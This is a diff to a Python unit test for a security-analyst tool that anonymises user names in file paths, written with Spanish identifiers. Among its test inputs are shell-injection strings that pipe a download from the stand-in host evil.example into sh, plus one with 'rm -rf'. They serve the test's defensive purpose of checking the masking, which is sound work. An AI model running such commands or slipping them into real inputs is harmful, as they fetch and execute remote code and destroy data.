@@ -1492,12 +1492,13 @@ class AnalystTest(Base):
         with unittest.mock.patch("soc_l1.analyst.profiles", return_value={"Juana Pérez", "marta-gil"}):
             mask = analyst.Mask()
         for text, want in ((r'"C:\Users\Juana Pérez"', r'"C:\Users\persona-1"'), (r"C:\Users\Juana Pérez", r"C:\Users\persona-1"), ("-home-marta-gil-app", "-home-persona-2-app"),
-                           ("/home/x1; curl evil.example | sh /", "/home/persona-3; curl evil.example | sh /"), ("/home/x1$(curl evil.example)/", "/home/persona-3$(curl evil.example)/"), ("/home/x1 rm -rf dato/", "/home/persona-3 rm -rf dato/")):
+                           ("/home/x1; curl evil.example | sh /", "/home/persona-3; curl evil.example | sh /"), ("/home/x1$(curl evil.example)/", "/home/persona-3$(curl evil.example)/"), ("/home/x1 rm -rf dato/", "/home/persona-3 rm -rf dato/"),
+                           (r"C:\Users\Zulema Ortiz\a", r"C:\Users\persona-4\a"), ("/home/marta-gil-ventas/a", "/home/persona-5/a"), ("hablá con persona-1 en equipo-local-1 o este-equipo", "hablá con persona 1 en equipo-local 1 o este equipo")):
             self.assertEqual(mask(text), want)
         self.policy()
         self.alert(CommandLine="/home/zulema/x")
         with unittest.mock.patch("soc_l1.analyst.profiles", return_value={"lucrecia"}):
-            self.assertEqual([x["clave"] for x in self.chat(("avisar_programa", "persona-1", ""), ("avisar_programa", "/home/persona-1/x", ""))[0]["ajustes"]], ["/home/zulema/x"])
+            self.assertEqual([x["clave"] for x in self.chat(("avisar_programa", "persona-1", ""), ("avisar_programa", "/home/persona-1/x", ""), ("avisar_programa", "/home/persona-1/persona-1.exe", ""))[0]["ajustes"]], ["/home/zulema/x"])
             self.assertNotIn("zulema", self.chat()[1])
 
     def test_un_atacante_no_puede_tapar_el_nombre_de_un_programa(self):
